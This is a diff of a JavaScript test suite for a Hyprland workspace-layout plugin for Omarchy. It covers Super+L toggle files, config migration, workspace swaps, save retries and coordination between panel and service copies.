-  assert.equal(next.profiles[0].assignments["6"], "scrolling")
-  assert.match(Model.generateLua(next, [6]), /W\.set_workspace\("6", "scrolling"\)/)
+test("Super+L never claims a workspace, whatever the file says", () => {
+  // Omarchy also writes these files for each busy workspace before it changes
+  // its default. A claim from one of them would pin a workspace that nobody
+  // assigned.
+  const config = Model.normalizeConfig({ profiles: [{ name: "default", assignments: { 6: "focus" } }] })
+  const file = (layout, stamp) => ({ layout, stamp })
+  for (const layout of ["scrolling", "dwindle", "floating", "lua:omarchy-wsl-even"]) {
+    assert.equal(Model.followOmarchyToggles(config, {}, { 3: file(layout, "new") }), null, layout)
+  }
 })
 
-test("a Super+L file that already matches is a no-op", () => {
-  const config = Model.normalizeConfig({
-    profiles: [{ name: "default", fallback: "dwindle", assignments: { 6: "scrolling" } }]
+test("Super+L to floating lets go of the workspace", () => {
+  // Omarchy floats the windows itself. A layout that stays assigned would claim
+  // a workspace on which nothing tiles.
+  const make = (profile) => Model.normalizeConfig({
+    layouts: [{ id: "focus", weights: [25, 50, 25] }], profiles: [Object.assign({ name: "default" }, profile)]
   })
-  assert.equal(Model.followOmarchyToggles(config, [{ workspace: 6, layout: "scrolling" }]), null)
+  const press = { 6: { layout: "floating", stamp: "new" } }
+  const own = Model.followOmarchyToggles(make({ assignments: { 6: "focus", 7: "focus" } }), {}, press)
+  assert.deepEqual(own.profiles[0].assignments, { 7: "focus" })
+  // With a default for all workspaces, the exception has to be written down.
+  const wide = Model.followOmarchyToggles(make({ fallback: "focus" }), { 6: { layout: "scrolling", stamp: "old" } }, press)
+  assert.deepEqual(wide.profiles[0].assignments, { 6: "hyprland" })
+  assert.equal(Model.isWorkspaceManaged(wide, 6), false)
+  // The same goes for the default of a monitor.
+  const screen = Model.followOmarchyToggles(make({ monitors: { "DP-1": "focus" } }), {}, press, { 6: "DP-1" })
+  assert.deepEqual(screen.profiles[0].assignments, { 6: "hyprland" })
+  // A file that did not change is no press, and neither is one from an earlier
+  // session.
+  assert.equal(Model.followOmarchyToggles(make({ assignments: { 6: "focus" } }), press, press), null)
+  assert.equal(Model.followOmarchyToggles(make({ assignments: { 6: "focus" } }), null, press), null)
 })
 
-test("startup import does not steal a custom layout from a stale Super+L file", () => {
-  const config = Model.normalizeConfig({
-    layouts: [{ id: "focus", name: "Focus", weights: [25, 50, 25] }],
-    profiles: [{ name: "default", fallback: "dwindle", assignments: { 6: "focus" } }]
-  })
-  assert.equal(
-    Model.followOmarchyToggles(config, [{ workspace: 6, layout: "scrolling" }], { onlyBuiltins: true }),
-    null
-  )
-  const live = Model.followOmarchyToggles(config, [{ workspace: 6, layout: "scrolling" }])
-  assert.equal(Model.layoutIdForWorkspace(live, 6), "scrolling")
+test("Super+L onto the default of Omarchy leaves no file, and still counts", () => {
+  const config = Model.normalizeConfig({ profiles: [{ name: "default",
+    assignments: { 1: "focus", 2: "master", 3: "focus" } }] })
+  const reply = (layouts) => ({ ids: Object.keys(layouts), monitors: {}, layouts })
+  const look = (layouts, record, doc) => Model.followLiveLayouts(doc || config, reply(layouts), record)
+
+  // Nothing replaced a layout that never showed up.
+  let record = look({ 1: "dwindle", 2: "dwindle", 3: "dwindle" }, null)
+  assert.deepEqual([record.confirmed, record.suspects, record.document], [{}, {}, null])
+  record = look({ 1: "dwindle", 2: "dwindle", 3: "dwindle" }, record)
+  assert.equal(record.document, null)
+
+  // hyprctl names another layout of the plugin for 1. That is still one of ours.
+  record = look({ 1: "even", 2: "master", 3: "focus" }, record)
+  assert.deepEqual(record.confirmed, { 1: "focus", 2: "master", 3: "focus" })
+
+  // The press. One reply is not enough, because a config reload looks the same.
+  record = look({ 1: "dwindle", 2: "master", 3: "focus" }, record)
+  assert.deepEqual([record.suspects, record.document], [{ 1: "dwindle" }, null])
+  assert.equal(look({ 1: "even", 2: "master", 3: "focus" }, record).document, null)
+  record = look({ 1: "dwindle", 2: "master", 3: "focus" }, record)
+  assert.deepEqual(record.document.profiles[0].assignments, { 2: "master", 3: "focus" })
+
+  // A pick in the panel is a new wish, not a change by somebody else.
+  const picked = JSON.parse(JSON.stringify(config))
+  picked.profiles[0].assignments[2] = "golden"
+  const seen = look({ 1: "even", 2: "master", 3: "focus" }, null)
+  assert.equal(look({ 1: "even", 2: "master", 3: "focus" }, look({ 1: "even", 2: "master", 3: "focus" }, seen, picked), picked).document, null)
 })
 
-test("the panel and the service follow Omarchy's Super+L files", () => {
-  const panel = fs.readFileSync(path.join(__dirname, "..", "Panel.qml"), "utf8")
-  const service = fs.readFileSync(path.join(__dirname, "..", "Service.qml"), "utf8")
-  assert.match(panel, /OmarchyToggleFollow/)
-  assert.match(service, /OmarchyToggleFollow/)
+test("a workspace that Super+L took stays taken under a layout for all workspaces", () => {
+  const sync = syncFixture()
+  sync.config = Model.normalizeConfig({ profiles: [{ name: "default", fallback: "focus" }] })
+  const live = (layout) => [{ id: 1, name: "1", monitor: "DP-1", tiledLayout: layout }]
+  sync.sync()
+  sync.reply(live("dwindle"))
+  sync.finish()
+  sync.confirm(live("lua:omarchy-wsl-focus"))
+  const look = (layout) => { sync.request(false); sync.reply(live(layout)) }
+  sync.refreshTimer.started = 0
+  look("dwindle")
+  assert.equal(sync.refreshTimer.started, 1, "a second look follows")
+  assert.deepEqual(sync.config.profiles[0].assignments, {})
+  look("dwindle")
+  assert.deepEqual(sync.config.profiles[0].assignments, { 1: "hyprland" })
+  // The new document first has to reach the disk.
+  assert.deepEqual([sync.workspaceRead.running, sync.syncProcess.running, sync.retryTimer.interval], [false, false, 60])
+  sync.drive()
+  sync.reply(live("dwindle"))
+  assert.doesNotMatch(sync.currentSync, /^W\.set_workspace\("1"/m)
+  assert.match(sync.currentSync, /^W\.set_workspace\("2", "lua:omarchy-wsl-focus"\)/m)
+})
+
+test("a document of an older release leaves the workspaces alone that nobody assigned", () => {
+  // What 1.4 saved for a user who picked one layout, for workspace 3.
+  const old = { version: 1, activeProfile: "default", layouts: Model.presets(),
+    profiles: [{ name: "default", fallback: "dwindle", manageNamed: false, assignments: { 3: "focus" } }] }
+  const config = Model.normalizeConfig(old)
+  assert.equal(config.version, 2)
+  assert.deepEqual([1, 3].map((ws) => Model.isWorkspaceManaged(config, ws)), [false, true])
+  // Dwindle for all workspaces was a pick here, and stays one.
+  const picked = JSON.parse(JSON.stringify(old))
+  picked.profiles[0].manageNamed = true
+  assert.equal(Model.normalizeConfig(picked).profiles[0].fallback, "dwindle")
+  // So does one that somebody writes by hand now.
+  assert.equal(Model.normalizeConfig({ version: 2, profiles: [{ fallback: "dwindle" }] }).profiles[0].fallback, "dwindle")
+  assert.equal(JSON.stringify(Model.normalizeConfig(config)), JSON.stringify(config), "once is enough")
+})
+
+test("a layout of the user keeps its places when Hyprland's monocle takes its id", () => {
+  const config = Model.normalizeConfig({ version: 1, layouts: [{ id: "monocle", name: "Monocle", weights: [80, 20] }],
+    profiles: [{ name: "default", fallback: "monocle", assignments: { 2: "monocle", 3: "dwindle" },
+      monitors: { "DP-1": "monocle" }, catches: { monocle: { foot: [1] } } }] })
+  assert.deepEqual(config.layouts.map((l) => [l.id, l.name]), [["monocle-custom", "Monocle"]])
+  const profile = config.profiles[0]
+  assert.deepEqual([profile.fallback, profile.assignments, profile.monitors],
+    ["monocle-custom", { 2: "monocle-custom", 3: "dwindle" }, { "DP-1": "monocle-custom" }])
+  assert.deepEqual(Object.keys(profile.catches), ["monocle-custom"])
+  assert.equal(Model.normalizeConfig({ version: 1, layouts: Model.presets(),
+    profiles: [{ assignments: { 2: "monocle" } }] }).profiles[0].assignments["2"], "monocle")
+})
+
+test("a Super+L file goes when the panel gives its workspace another layout", () => {
+  const config = Model.normalizeConfig({ profiles: [{ name: "default", monitors: { "DP-2": "golden" },
+    assignments: { 2: "focus", 3: "scrolling" } }] })
+  const snapshot = Object.fromEntries([["2", "scrolling"], ["3", "scrolling"], ["5", "floating"], ["12", "floating"]]
+    .map(([id, layout]) => [id, { layout, stamp: "s" }]))
+  // 3 agrees with its file, and nobody claimed 5.
+  assert.deepEqual(Model.staleOmarchyToggles(config, snapshot, { 12: "DP-2" }), ["2", "12"])
+  assert.deepEqual(Model.staleOmarchyToggles(config, null, {}), [])
+  // Omarchy writes down what a busy workspace runs before it changes its
+  // default. A layout of this plugin has no place there.
+  const pinned = Model.parseOmarchyToggleSnapshot("\u001e7\u001fs\u001fo.workspace_mode({ workspace = \"7\", mode = \"lua:omarchy-wsl-even\" })\n")
+  assert.equal(pinned["7"].layout, "lua:omarchy-wsl-even")
+  assert.deepEqual(Model.staleOmarchyToggles(config, pinned, {}), ["7"])
+})
+
+test("the panel and the service let go when Super+L takes a workspace", () => {
+  // The watcher lives in the sync component, so neither has one of its own.
+  const read = (name) => fs.readFileSync(path.join(__dirname, "..", name), "utf8")
+  assert.match(read("HyprlandSync.qml"), /OmarchyToggleFollow \{/)
+  assert.match(read("Panel.qml"), /function onFollowed\(document\) \{ store\.save\(document\) \}/)
+  assert.match(read("Service.qml"), /onFollowed: function\(document\) \{ store\.save\(document\) \}/)
+  assert.doesNotMatch(read("Panel.qml") + read("Service.qml"), /OmarchyToggleFollow \{/)
+})
+
+test("the panel holds the keyboard while a command changes the windows", () => {
+  // Hyprland gives the keyboard to a window when the visible workspace gets
+  // another layout. What the user types next went to that window.
+  const read = (name) => fs.readFileSync(path.join(__dirname, "..", name), "utf8")
+  assert.match(read("HyprlandSync.qml"), /readonly property bool busy: workspaceRead\.running \|\| syncProcess\.running\s*\|\| gatherProcess\.running \|\| swapProcess\.running/)
+  assert.match(read("Panel.qml"), /onBusyChanged: root\.holdKeyboard\(busy\)\s*onRan: root\.holdKeyboard\(false\)/)
+  // The panel can be open in one copy while another one runs the command.
+  assert.match(read("HyprlandSync.qml"), /Shared\.tell\("noteRun", true\)/)
+  assert.match(read("HyprlandSync.qml"), /Shared\.tell\("noteRun", false\)/)
 })
 
 // ----------------------------------------------------------------- loader
@@ -2511,7 +3101,13 @@ test("the Lua engine places windows exactly where the panel previews them",
       Model.normalizeLayout({ id: "q", weights: [50, 50], orientation: "rows",
         cells: [[30, { weight: 70, parts: [25, 25, 50] }], 1], underfill: "hold" }),
       Model.normalizeLayout({ id: "r", weights: [100],
-        cells: [[{ weight: 50, parts: [50, 50] }, 50]], overflow: "extend" })
+        cells: [[{ weight: 50, parts: [50, 50] }, 50]], overflow: "extend" }),
+      // Numbers that a user's edits left behind, with each way to have more or
+      // fewer windows than places.
+      Model.normalizeLayout({ id: "s", weights: [40, 60], numbers: [1, 2] }),
+      Model.normalizeLayout({ id: "t", weights: [50, 30, 20], numbers: [3, 1, 2], underfill: "rescale", overflow: "extend" }),
+      Model.normalizeLayout({ id: "u", weights: [60, 40], cells: [2, 1], numbers: [1, 3, 2], overflow: "first" }),
+      Model.normalizeLayout({ id: "v", weights: [30, 70], numbers: [1, 2], underfill: "hold", overflow: "last" })
     ])
 
     const specs = layouts.map((l) => Model.layoutSpecLua(l)).join("\n")
@@ -2768,6 +3364,23 @@ test("a swap with one live workspace first makes the other exist, then lets it g
   ])
 })
 
+test("a swap takes along what the runtime knows by number", () => {
+  const prelude = [swapLuaPrelude([
+    { id: 2, name: "A", layout: "lua:omarchy-wsl-focus" }, { id: 7, name: "B", layout: "dwindle" }
+  ]), "_G.__omarchy_wsl = { owned = { ['2'] = 'claim' }, slots = { ['2'] = 'apps', ['7'] = 'others' } }"].join("\n")
+  const out = runLua([prelude, Model.evalPayload(Model.swapWorkspacesLua(2, 7)), "local W = _G.__omarchy_wsl",
+    "print(W.owned['2'], W.owned['7'], W.slots['2'], W.slots['7'], W.windows)"].join("\n"))
+  assert.equal(out.trim().split(/\s+/).join(" "), "nil claim others apps nil")
+})
+
+test("a swap works while a named workspace without an id is open", () => {
+  const prelude = [swapLuaPrelude([
+    { id: 2, name: "A", layout: "master" }, { id: 7, name: "B", layout: "dwindle" }
+  ]), "byId.code = { name = 'code', addressable_name = 'code', tiled_layout = 'dwindle' }"].join("\n")
+  assert.deepEqual(runSwapLua(prelude, 2, 7).filter((line) => line.startsWith("move")),
+    ["move A 2147483647", "move B 2", "move A 7"])
+})
+
 test("a workspace that could not be made to exist stops the swap before anything moves", () => {
   const prelude = swapLuaPrelude([{ id: 7, name: "B", layout: "master" }], { refreshIgnored: true })
   assert.throws(() => runSwapLua(prelude, 2, 7), /workspace 2 could not be created/)
@@ -2803,7 +3416,7 @@ test("swapping two workspaces asks Hyprland first and the document second", () =
   // Its own process: the sync queue is latest-wins, and the gather queue never
   // reports back, which a swap must.
   assert.match(sync, /id: swapProcess/)
-  assert.match(sync, /if \(!active \|\| lua === "" \|\| swapping\) return false/)
+  assert.match(sync, /if \(!active \|\| lua === "" \|\| swapping \|\| Shared\.state\.swapper\) return false/)
   assert.match(sync, /signal swapped\(string from, string to, string profile\)/)
   assert.match(sync, /signal swapFailed\(string from, string to, string message\)/)
 
@@ -2826,7 +3439,7 @@ test("a workspace's menu offers a swap with each other numbered workspace in the
   // menu is on, and nothing while a swap is already underway.
   assert.match(qml, /if \(self === null \|\| sync\.swapping\) return \[\]/)
   assert.match(qml, /return workspaceRow\.filter\(/)
-  assert.match(qml, /out\.push\(\{ key: "swap:" \+ targets\[t\], label: "Swap with workspace " \+ root\.displayWorkspaceLabel\(targets\[t\], false\) \}\)/)
+  assert.match(qml, /return \{ key: "swap:" \+ target, label: displayWorkspaceLabel\(target, false\) \}/)
   // The menu and the command line go through the same entry point.
   assert.match(qml, /else if \(key\.indexOf\("swap:"\) === 0\) swapWorkspaces\(workspace, key\.slice\(5\)\)/)
 })
@@ -2834,7 +3447,8 @@ test("a workspace's menu offers a swap with each other numbered workspace in the
 function storeFixture() {
   const state = {
     Model, config: Model.defaultConfig(), ready: false, fromDisk: false,
-    lastError: "", revision: 0, missingReads: 0, retryRead: false, sourceToken: "missing",
+    lastError: "", revision: 0, missingReads: 0, saveTries: 0, retryRead: false, sourceToken: "missing",
+    saveRetry: { running: false, restart() { this.running = true }, stop() { this.running = false } },
     path: "/config/workspace-layout.json", loads: [], writes: [],
     FileViewError: { FileNotFound: 2, PermissionDenied: 3 },
     console: { warn() {} },
@@ -2842,7 +3456,7 @@ function storeFixture() {
     file: { setText(text) { state.writes.push(text) }, reload() {} }
   }
   state.root = state
-  for (const name of ["apply", "save", "mutate", "stage", "adopt", "readFailed", "finishPresence"]) {
+  for (const name of ["apply", "save", "write", "saveFailed", "mutate", "stage", "adopt", "readFailed", "finishPresence"]) {
     state[name] = qmlFunction("ConfigStore.qml", name, state)
   }
   return state
@@ -2856,6 +3470,33 @@ test("a pending config read cannot authorize a save or replace the document", ()
   assert.equal(store.mutate(draft => { draft.activeProfile = "other" }), false)
   assert.equal(store.stage(draft => { draft.layouts = [] }), false)
   assert.deepEqual(store.writes, [])
+})
+
+test("a failed save is written again, a few times", () => {
+  // Hyprland refuses a layout that is not on the disk yet. Without a second
+  // write, one full disk would block each change until the next start.
+  const store = storeFixture()
+  store.adopt("{}")
+  store.mutate(draft => { draft.profiles[0].assignments = { 2: "focus" } })
+  store.saveFailed()
+  assert.deepEqual([store.saveRetry.running, store.writes.length], [true, 1])
+  assert.match(store.lastError, /Cannot save the layout config/)
+  for (let i = 0; i < 9; i++) {
+    if (!store.saveRetry.running) break
+    store.saveRetry.running = false
+    store.saveTries++
+    store.write()
+    store.saveFailed()
+  }
+  assert.deepEqual([store.saveRetry.running, store.writes.length], [false, 6])
+  assert.equal(store.writes[5], store.writes[0])
+  assert.equal(store.sourceToken, Model.contentToken(store.writes[5]))
+  // The next edit starts over. A file that somebody else wrote ends it.
+  store.mutate(draft => { draft.profiles[0].assignments = {} })
+  store.saveFailed()
+  assert.equal(store.saveRetry.running, true)
+  store.adopt("{}")
+  assert.equal(store.saveRetry.running, false)
 })
 
 test("a confirmed first run becomes ready without a config write", () => {
@@ -2895,7 +3536,7 @@ test("read failures and invalid JSON preserve the last good custom config", () =
   assert.deepEqual(store.writes, [])
 })
 
-test("Super+L snapshots preserve file identity and ignore unrelated contents", () => {
+test("a Super+L snapshot keeps the identity of each file and ignores other contents", () => {
   const record = (id, stamp, content) => "\u001e" + id + "\u001f" + stamp + "\u001f" + content + "\n"
   const snapshot = Model.parseOmarchyToggleSnapshot(
     record(4, "first", 'hl.workspace_rule({ workspace = "4", layout = "dwindle" })') +
@@ -2904,49 +3545,266 @@ test("Super+L snapshots preserve file identity and ignore unrelated contents", (
   assert.deepEqual(snapshot, {
     2: { layout: "scrolling", stamp: "second" }, 4: { layout: "dwindle", stamp: "first" }
   })
-  assert.deepEqual(Model.omarchyToggleChanges(snapshot, snapshot, {}), [])
-  const changed = { ...snapshot, 2: { layout: "scrolling", stamp: "rewritten" } }
-  assert.deepEqual(Model.omarchyToggleChanges(snapshot, changed, {}), [
-    { workspace: "2", layout: "scrolling", onlyBuiltins: false }
-  ])
-  assert.deepEqual(Model.omarchyToggleChanges(snapshot, { 4: snapshot[4] }, {}), [])
-  assert.deepEqual(Model.omarchyToggleChanges(snapshot, snapshot, { 4: true }), [
-    { workspace: "4", layout: "dwindle", onlyBuiltins: false }
-  ])
 })
 
-test("a Super+L startup scan protects custom monitor defaults", () => {
-  const config = Model.normalizeConfig({
-    profiles: [{ name: "default", monitors: { "DP-1": "focus" }, assignments: { 4: "golden" } }]
-  })
-  const snapshot = { 2: { layout: "scrolling", stamp: "old" }, 4: { layout: "dwindle", stamp: "old" } }
-  const changes = Model.omarchyToggleChanges(null, snapshot, {})
-  assert.equal(Model.followOmarchyToggles(config, changes, { workspaceMonitors: { 2: "DP-1" } }), null)
-  const updated = Model.followOmarchyToggles(config,
-    Model.omarchyToggleChanges(snapshot, { ...snapshot, 2: { layout: "scrolling", stamp: "new" } }, {}),
-    { workspaceMonitors: { 2: "DP-1" } })
-  assert.equal(Model.layoutIdForWorkspace(updated, 2, "DP-1"), "scrolling")
-  assert.equal(Model.layoutIdForWorkspace(updated, 4), "golden")
-})
+const SHARED = ["copies", "state", "join", "leave", "elect", "tell", "refresh", "endSwap"]
 
-function syncFixture() {
+// One copy of HyprlandSync. Copies that get the same `shared` are in the same
+// shell process.
+function syncFixture(shared = qmlLibrary("Shared.js", SHARED), rank = 1) {
+  const timer = () => ({ interval: 0, started: 0, restart() { this.started++ } })
   const state = {
-    Model, config: Model.defaultConfig(), active: true, syncWanted: false,
-    pendingSync: "", currentSync: "", pendingGathers: [], pendingPreview: "",
-    sourceToken: "", documentPath: "/config/workspace-layout.json", pendingToken: "", currentToken: "",
+    Model, Shared: shared, rank, leads: false, config: Model.defaultConfig(), active: true,
+    syncWanted: false, syncForced: false, retryDelay: 1000,
+    pendingSync: "", currentSync: "", pendingGathers: [], pendingPreview: "", lastError: "", applied: false,
+    followed(document) { this.config = document },
+    sourceToken: "", documentPath: "/config/workspace-layout.json", pendingToken: "", currentToken: "", currentReleases: [],
     swapping: false, swapInFlight: false, pendingSwap: "", swapFrom: "", swapTo: "", swapProfile: "",
-    workspacesReady: false, liveWorkspaceMonitors: {}, liveWorkspaceLayouts: {}, monitorBlocks: {}, monitorBlocksLoaded: true, previousWorkspaceNames: null,
-    workspacesRead() {}, workspacesRenamed() {}
+    workspacesReady: false, live: { monitors: {}, layouts: {} }, monitorBlocks: {}, monitorBlocksLoaded: true,
+    get liveWorkspaceMonitors() { return Model.mergeMonitorBlockOwners(this.live.monitors, this.monitorBlocks) },
+    get liveWorkspaceLayouts() { return this.live.layouts },
+    refreshTimer: timer(), retryTimer: timer(),
+    workspacesRenamed() {}, swapFailed() {}
   }
   state.root = state
   for (const name of ["workspaceRead", "syncProcess", "gatherProcess", "previewProcess", "swapProcess"]) {
     state[name] = { running: false, command: [] }
   }
-  for (const name of ["sync", "drive", "acceptWorkspaces", "gather", "launch", "swap"]) {
+  for (const name of ["sync", "refresh", "request", "drive", "acceptWorkspaces", "settle", "syncFailed", "letGo", "forgetApplied",
+    "adoptLive", "adoptResult", "adoptRenames", "abortPendingSwap", "gather", "launch", "swap", "preview", "flushPreview"]) {
     state[name] = qmlFunction("HyprlandSync.qml", name, state)
+  }
+  shared.join(state)
+  // What the process handlers do with the two replies.
+  state.reply = (workspaces) => {
+    state.workspaceRead.running = false
+    if (state.acceptWorkspaces(JSON.stringify(workspaces || []))) state.drive()
+  }
+  state.finish = () => {
+    state.syncProcess.running = false
+    shared.state.applied = state.currentSync
+    state.currentReleases.forEach((id) => delete shared.state.released[id])
+    state.settle()
+    state.request(false)
+  }
+  // The read that follows each sync, on the same workspaces.
+  state.confirm = (workspaces) => {
+    assert.equal(state.workspaceRead.running, true)
+    state.reply(workspaces)
   }
   return state
 }
+
+test("one copy leads, and the service goes before a panel", () => {
+  const shared = qmlLibrary("Shared.js", SHARED)
+  const [left, right] = [syncFixture(shared), syncFixture(shared)]
+  assert.deepEqual([left.leads, right.leads], [true, false], "the first panel leads")
+  const service = syncFixture(shared, 0)
+  assert.deepEqual([left.leads, right.leads, service.leads], [false, false, true])
+  shared.leave(left)
+  assert.equal(service.leads, true, "a monitor that goes away changes nothing")
+  shared.leave(service)
+  assert.deepEqual([left.leads, right.leads], [false, true], "a copy that left cannot lead")
+  shared.state.applied = "old"
+  shared.leave(right)
+  assert.deepEqual([shared.copies.length, shared.state.applied, shared.state.leader], [0, "", null])
+})
+
+test("a background change reaches Hyprland once, whatever the number of copies", () => {
+  const shared = qmlLibrary("Shared.js", SHARED)
+  const panel = syncFixture(shared)
+  const service = syncFixture(shared, 0)
+  const live = [{ id: 2, name: "2", monitor: "DP-1", tiledLayout: "master" }]
+  // Every copy sees the document change. Only the leader starts its timer.
+  service.refreshTimer.started = 0
+  for (const copy of [panel, service]) copy.refresh()
+  assert.deepEqual([panel.refreshTimer.started, service.refreshTimer.started], [0, 1])
+  service.request(false)
+  service.reply(live)
+  assert.equal(service.syncProcess.running, true)
+  service.finish()
+  // The others learn what Hyprland said without a process of their own.
+  assert.equal(panel.workspaceRead.running, false)
+  assert.deepEqual([panel.applied, panel.workspacesReady, panel.liveWorkspaceLayouts["2"]], [true, true, "master"])
+  assert.equal(panel.liveWorkspaceMonitors["2"], "DP-1")
+  // One more read, and nothing changed, so nothing runs in the compositor.
+  service.confirm(live)
+  assert.equal(service.syncProcess.running, false)
+
+  // An action runs in the panel that the user works in, also when it leads
+  // nothing and the rules are the same.
+  panel.sync()
+  panel.reply(live)
+  assert.equal(panel.syncProcess.running, true)
+  panel.finish()
+  panel.confirm(live)
+  service.request(false)
+  service.reply(live)
+  assert.equal(service.syncProcess.running, false, "the leader has nothing to add")
+
+  // A drag changes a layout behind the record, so the next change must not be
+  // skipped.
+  panel.preview(Model.findLayout(panel.config, "focus"))
+  panel.previewProcess.running = false
+  service.request(false)
+  service.reply(live)
+  assert.equal(service.syncProcess.running, true)
+
+  // A panel on a new monitor starts with what the others know.
+  const late = syncFixture(shared)
+  assert.deepEqual([late.leads, late.workspacesReady, late.liveWorkspaceMonitors["2"]], [false, true, "DP-1"])
+})
+
+test("a sync that fails is tried again, less and less often", () => {
+  const shared = qmlLibrary("Shared.js", SHARED)
+  const panel = syncFixture(shared)
+  const service = syncFixture(shared, 0)
+  const waits = []
+  for (let i = 0; i < 7; i++) {
+    service.syncFailed("no answer")
+    waits.push(service.retryTimer.interval)
+  }
+  assert.deepEqual(waits, [1000, 2000, 4000, 8000, 16000, 30000, 30000])
+  assert.equal(panel.lastError, "no answer", "the panel shows what went wrong in the service")
+  service.request(false)
+  service.reply([])
+  service.finish()
+  assert.deepEqual([panel.lastError, service.retryDelay], ["", 1000])
+
+  // Two copies that save at the same time are no error. A document that keeps
+  // changing, or that this copy cannot read, is.
+  service.syncFailed("error: " + Model.CONFIG_CHANGED)
+  assert.equal(panel.lastError, "")
+  service.syncFailed(Model.CONFIG_CHANGED)
+  service.syncFailed(Model.CONFIG_CHANGED)
+  assert.equal(panel.lastError, Model.CONFIG_CHANGED)
+})
+
+test("a pick right after Super+L is a new claim", () => {
+  const shared = qmlLibrary("Shared.js", SHARED)
+  const panel = syncFixture(shared)
+  const service = syncFixture(shared, 0)
+  const live = [{ id: 1, name: "1", monitor: "DP-1", tiledLayout: "lua:omarchy-wsl-focus" }]
+  const picked = Model.defaultConfig()
+  picked.profiles[0].assignments = { 1: "focus" }
+  for (const copy of [panel, service]) Object.assign(copy, { config: picked, sourceToken: "0a1b2c3d" })
+  panel.sync()
+  panel.reply(live)
+  panel.finish()
+  panel.confirm(live)
+
+  // The watcher in the service lets go. Before its sync runs, the user picks the
+  // same layout again, so the document is what it was.
+  service.letGo(Model.defaultConfig())
+  assert.deepEqual(Object.keys(shared.state.released), ["1"])
+  service.config = picked
+  panel.sync()
+  panel.reply(live)
+  assert.match(panel.syncProcess.command[2], /if actual ~= expected[\s\S]*W\.let_go\("1"\)[\s\S]*W\.begin_workspaces\(\)/)
+  assert.doesNotMatch(panel.currentSync, /W\.let_go\("1"\)/, "the generated file does not repeat it")
+  panel.finish()
+  assert.deepEqual(shared.state.released, {})
+  panel.confirm(live)
+  assert.equal(panel.syncProcess.running, false)
+})
+
+test("the plugin knows which workspaces a document lets go of", () => {
+  const before = Model.normalizeConfig({ profiles: [{ name: "a", assignments: { 1: "focus", 4: "even", "name:code": "even" },
+    monitors: { "DP-1": "focus" } }] })
+  const after = Model.normalizeConfig({ profiles: [{ name: "a", assignments: { 4: "even", 2: "hyprland" },
+    monitors: { "DP-1": "focus" } }] })
+  // 2 follows its monitor until now, 1 is not open, and 3 keeps its layout.
+  assert.deepEqual(Model.releasedWorkspaces(before, after, { 2: "DP-1", 3: "DP-1", 5: "DP-2" }).sort(), ["1", "2", "name:code"])
+  assert.equal(Model.letGoLua([]), "")
+})
+
+test("the other copies wait while one swaps two workspaces", () => {
+  const shared = qmlLibrary("Shared.js", SHARED)
+  const panel = syncFixture(shared)
+  const service = syncFixture(shared, 0)
+  assert.equal(panel.swap(2, 7), true)
+  assert.equal(service.swap(3, 4), false)
+  service.request(false)
+  assert.equal(service.workspaceRead.running, false)
+  panel.swapping = panel.swapInFlight = false
+  shared.endSwap()
+  assert.equal(service.workspaceRead.running, true)
+  // A panel that goes away in the middle holds up nobody.
+  service.workspaceRead.running = false
+  panel.swap(2, 7)
+  shared.leave(panel)
+  assert.equal(shared.state.swapper, null)
+})
+
+// Run the shell half of the Super+L watcher on real files.
+function toggleFolder(files) {
+  const dir = fs.mkdtempSync(path.join(require("node:os").tmpdir(), "wsl-toggles-"))
+  const write = (name, layout) => fs.writeFileSync(path.join(dir, name),
+    'o.workspace_mode({ workspace = "' + name.replace(".lua", "") + '", mode = "' + layout + '" })\n')
+  for (const name in files) write(name, files[name])
+  const scan = (forget) => {
+    const args = Model.omarchyToggleScanArgs(dir, forget)
+    const run = childProcess.spawnSync(args[0], args.slice(1), { encoding: "utf8" })
+    assert.equal(run.status, 0, run.stderr)
+    return Model.parseOmarchyToggleSnapshot(run.stdout)
+  }
+  return { dir, write, scan, done: () => fs.rmSync(dir, { recursive: true, force: true }) }
+}
+
+test("the Super+L reader deletes a file only when nobody wrote it since", () => {
+  const folder = toggleFolder({ "2.lua": "scrolling", "3.lua": "master", "default.lua": "floating", "notes.txt": "master" })
+  try {
+    const first = folder.scan({})
+    assert.deepEqual(Object.keys(first), ["2", "3"])
+    assert.equal(first["2"].layout, "scrolling")
+    // The user presses the key again on 3 between the read and the delete.
+    folder.write("3.lua", "master")
+    const second = folder.scan({ 2: first["2"].stamp, 3: first["3"].stamp, 9: "none" })
+    assert.deepEqual(Object.keys(second), ["3"])
+    assert.notEqual(second["3"].stamp, first["3"].stamp)
+    assert.deepEqual(fs.readdirSync(folder.dir).sort(), ["3.lua", "default.lua", "notes.txt"])
+  } finally {
+    folder.done()
+  }
+})
+
+test("only Omarchy's own files wake the reader", () => {
+  const state = { Model, watchStarts: 3, watchProcess: { running: true }, scans: 0, looks: 0,
+    noticeName: "workspace-layout-notification", pressed() { state.looks++ } }
+  state.scanTimer = { restart() { state.scans++ } }
+  const watched = qmlFunction("OmarchyToggleFollow.qml", "watched", state)
+  // A clipboard tool, an editor, and other state of Omarchy do not count.
+  for (const line of ["CLOSE_WRITE,CLOSE cliphist.db", "MOVED_TO .goutputstream-AB", "CLOSE_WRITE,CLOSE theme.name", "DELETE x.lua"]) {
+    watched(line)
+  }
+  assert.deepEqual([state.scans, state.looks], [0, 0])
+  for (const line of ["CLOSE_WRITE,CLOSE 4.lua", "MOVED_TO 121.lua", "DELETE 6.lua"]) watched(line)
+  assert.deepEqual([state.scans, state.looks], [3, 3])
+  // Omarchy told the user about a new layout. The live one says which.
+  watched("CLOSE_WRITE,CLOSE workspace-layout-notification")
+  assert.deepEqual([state.scans, state.looks, state.watchProcess.running], [3, 4, true])
+  // The folder went away. The watch has to start again on the new one.
+  watched("DELETE_SELF ")
+  assert.equal(state.watchProcess.running, false)
+})
+
+test("a file that the panel made wrong is deleted after the layout applied", () => {
+  const config = Model.normalizeConfig({ profiles: [{ name: "default", assignments: { 2: "focus", 3: "scrolling" } }] })
+  const state = { Model, config, active: true, workspaceMonitors: {}, pendingForget: {}, scans: 0,
+    snapshot: { 2: { layout: "scrolling", stamp: "a" }, 3: { layout: "scrolling", stamp: "b" } } }
+  state.scanTimer = { restart() { state.scans++ } }
+  state.forget = qmlFunction("OmarchyToggleFollow.qml", "forget", state)
+  const prune = qmlFunction("OmarchyToggleFollow.qml", "prune", state)
+  prune()
+  assert.deepEqual([state.scans, state.pendingForget], [1, { 2: "a" }])
+  // A swap names both numbers, also one without a file.
+  state.pendingForget = {}
+  state.forget(["3", "9"])
+  assert.deepEqual([state.scans, state.pendingForget], [2, { 3: "b" }])
+  state.active = false
+  prune()
+  assert.equal(state.scans, 2)
+})
 
